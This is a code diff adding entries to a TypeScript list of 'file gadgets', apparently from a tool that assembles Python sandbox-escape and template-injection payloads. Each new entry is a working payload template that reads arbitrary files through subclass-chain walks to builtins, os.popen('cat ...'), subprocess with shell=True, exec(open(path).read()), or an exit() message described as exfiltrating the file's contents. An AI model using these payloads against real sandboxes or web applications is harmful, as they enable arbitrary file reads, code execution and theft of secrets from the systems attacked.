@@ -102,4 +102,66 @@ export const fileGadgets: Gadget[] = [
     template: "__import__('io').open({path}).read()",
     priority: 5,
   },
+
+  // === File read via subclass chain ===
+  {
+    id: 'file_subclass_get_data',
+    description: 'subclass → FileLoader.get_data(".", path) — reads file data via loader',
+    produces: 'file_read',
+    requires: { base: 'class_obj' },
+    template: "{base}.__class__.__bases__[0].__subclasses__()[96].__init__.__globals__['__builtins__']['open']({path}).read()",
+    priority: 7,
+  },
+  {
+    id: 'file_subclass_import_os_popen_cat',
+    description: "subclass → builtins → import os → popen('cat ' + path).read()",
+    produces: 'file_read',
+    requires: { base: 'class_obj' },
+    template: "{base}.__class__.__bases__[0].__subclasses__()[40].__init__.__globals__['__builtins__']['__import__']('os').popen('cat ' + {path}).read()",
+    priority: 8,
+  },
+
+  // === File read via one-liner inline import ===
+  {
+    id: 'file_one_liner_os_popen_cat',
+    description: "builtins['__import__']('os').popen('cat ' + path).read() — one-liner cat via os",
+    produces: 'file_read',
+    requires: { builtins: 'builtins' },
+    template: "{builtins}['__import__']('os').popen('cat ' + {path}).read()",
+    priority: 5,
+  },
+  {
+    id: 'file_one_liner_subprocess_cat',
+    description: "builtins['__import__']('subprocess').check_output('cat ' + path, shell=True) — one-liner cat via subprocess",
+    produces: 'file_read',
+    requires: { builtins: 'builtins' },
+    template: "{builtins}['__import__']('subprocess').check_output('cat ' + {path}, shell=True)",
+    priority: 5,
+  },
+  {
+    id: 'file_one_liner_import_io_open',
+    description: "builtins['__import__']('io').open(path).read() — one-liner io.open",
+    produces: 'file_read',
+    requires: { builtins: 'builtins' },
+    template: "{builtins}['__import__']('io').open({path}).read()",
+    priority: 4,
+  },
+
+  // === Execution-side-effect file reads ===
+  {
+    id: 'file_exec_open_read',
+    description: 'exec(open(path).read()) — reads and executes Python file',
+    produces: 'file_read',
+    requires: {},
+    template: 'exec(open({path}).read())',
+    priority: 8,
+  },
+  {
+    id: 'file_exit_leak',
+    description: 'exit(open(path).read()) — exfiltrates file content via exit message',
+    produces: 'file_read',
+    requires: {},
+    template: 'exit(open({path}).read())',
+    priority: 10,
+  },
 ];
